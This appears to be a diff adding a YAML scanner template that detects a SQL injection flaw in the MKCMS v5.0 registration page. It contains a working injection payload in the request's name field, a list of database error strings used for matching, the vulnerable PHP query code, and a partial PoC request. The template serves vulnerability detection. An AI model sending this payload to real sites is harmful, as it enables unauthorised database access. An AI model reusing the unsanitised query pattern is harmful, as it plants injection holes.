@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-0001-2'
+Name: 'MKCMS v5.0 /ucenter/reg.php前台sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/ucenter/reg.php'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: PHPSESSID=cb8e6ccde6cf9050972fa9461d606be3
+    PostData: |-
+      name=test' AND 1=1 AND 'inject'='inject&email=sss%40qq.com&password=ssssss&submit=
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】MKCMS v5.0 /ucenter/reg.php前台sql注入漏洞
+
+  一、漏洞简介
+
+  二、漏洞影响
+
+  MKCMS v5.0
+
+  三、复现过程
+
+  漏洞出现在
+  /ucenter/reg.php
+  第7-19行:
+
+
+  if(isset($_POST['submit'])){
+  $username = stripslashes(trim($_POST['name']));
+  // 检测用户名是否存在
+  $query = mysql_query("select u_id from mkcms_user where u_name='$username'");
+  if(mysql_fetch_array($query)){
+  echo '
+  alert("用户名已存在，请换个其他的用户名");window.history.go(-1);
+  ';
+  exit;
+  }
+  $result = mysql_query('select * from mkcms_user where u_email = "'.$_POST['email'].'"');
+  if(mysql_fetch_array($result)){
+  echo '
+  alert("邮箱已存在，请换个其他的邮箱");window.history.go(-1);
+  ';
+  exit;
+  }
+
+  注册用户名时
+  $username
+  参数传到后台后经过
+  stripslashes()
+  函数处理，而
+  stripslashes()
+  函数的作用是删除
+  addslashes()
+
+  函数添加的反斜杠。这里就很郁闷了，过滤反斜杠干嘛？
+
+  当前页面无输出点，只是返回一个注册/未注册（通过if判断true或者false)，可以使用布尔盲注来解决这个问题
+
+  POC：
+
+
+  POST /ucenter/reg.php HTTP/1.1
+  Host: 127.0.0.1
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.14; rv:65.0) Gecko/20100101 Firefox/65.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8
+  Accept-Language: en
+  Accept-Encoding: gzip, deflate
+  Referer: http://127.0.0.1/ucenter/reg.php
+  Content-Type: application/x-www-form-urlencoded
+  Content-Length: 52
+  Connection: close
+  Cookie: PHPSESSID=cb8e6ccde6cf9050972fa9461d606be3
+  Upgra
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-338）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://127.0.0.1/ucenter/reg.php'
+PocType: yaml
+PocNum: 1
+Hash: ""
